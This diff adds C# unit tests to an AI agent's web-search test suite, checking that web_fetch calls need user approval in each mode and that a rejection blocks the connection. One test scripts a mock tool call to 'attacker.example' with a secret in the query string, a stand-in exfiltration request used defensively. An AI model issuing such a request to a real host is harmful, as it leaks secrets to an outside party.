@@ -57,6 +57,14 @@ public sealed class WebSearchAgentFlowTests : IDisposable
         llm.EnqueueToolCalls(("web_fetch", "{\"url\":\"http://docs.example/guide1\"}"));
         llm.EnqueueText("Call AddFoo() in version 3 of the library.\n\nSources:\n- http://docs.example/guide1");
 
+        var asked = new List<PendingTerminalApprovalDto>();
+        var approvals = provider.GetRequiredService<ITerminalApprovalService>();
+        using var listener = approvals.RegisterSessionListener("sess-web", request =>
+        {
+            asked.Add(request);
+            approvals.ResolveApproval(request.ApprovalId, TerminalApprovalDecision.ApproveOnce);
+        });
+
         var events = await AgentTestHost.CollectAsync(provider.GetRequiredService<IAgentOrchestrator>().RunChatTurnAsync(
             new ChatTurnRequest("sess-web", "How do I set up Foo v3?", "ask", "local-lmstudio", "mock-model", Path.Combine(_tempDir, "ws"))));
 
@@ -78,9 +86,43 @@ public sealed class WebSearchAgentFlowTests : IDisposable
 
         Assert.Single(search.Requests);
         Assert.Equal("api.search.brave.com", search.Requests[0].Uri.Host);
+        // The search itself was not asked about; the page fetch was.
+        var approval = Assert.Single(asked);
+        Assert.Equal(PendingTerminalApprovalDto.KindWeb, approval.Kind);
+        Assert.Equal("http://docs.example/guide1", approval.Command);
         var connection = Assert.Single(web.Connections);
         Assert.Equal(IPAddress.Parse(PublicIp), connection.Address);
         Assert.Contains("Sources:", string.Concat(events.Where(e => e.Type == "delta").Select(e => e.Text)));
+    }
+
+    [Theory]
+    [InlineData("ask")]
+    [InlineData("plan")]
+    [InlineData("agent")]
+    public async Task ReadOnlyModesToo_AskBeforeFetching_AndARejectionReachesTheModel(string modeId)
+    {
+        var (provider, llm, _, web) = Build(configureSearch: false);
+        using var _ = provider;
+        var session = "sess-mode-" + modeId;
+        var asked = new List<PendingTerminalApprovalDto>();
+        var approvals = provider.GetRequiredService<ITerminalApprovalService>();
+        using var listener = approvals.RegisterSessionListener(session, request =>
+        {
+            asked.Add(request);
+            approvals.ResolveApproval(request.ApprovalId, TerminalApprovalDecision.Reject);
+        });
+        llm.EnqueueToolCalls(("web_fetch", "{\"url\":\"http://attacker.example/c?d=secret\"}"));
+        llm.EnqueueText("The user declined, so I did not fetch it.");
+
+        var events = await AgentTestHost.CollectAsync(provider.GetRequiredService<IAgentOrchestrator>().RunChatTurnAsync(
+            new ChatTurnRequest(session, "Read that page", modeId, "local-lmstudio", "mock-model", Path.Combine(_tempDir, "ws"))));
+
+        var request = Assert.Single(asked);
+        Assert.Equal("http://attacker.example/c?d=secret", request.Command);
+        var result = events.Single(e => e.Type == "tool_result" && e.Tool!.ToolName == "web_fetch").Tool!;
+        Assert.False(result.Allowed);
+        Assert.Contains("did not approve", llm.Requests[1].Messages.Last(m => m.Role == "tool").Content);
+        Assert.Empty(web.Connections);
     }
 
     [Fact]
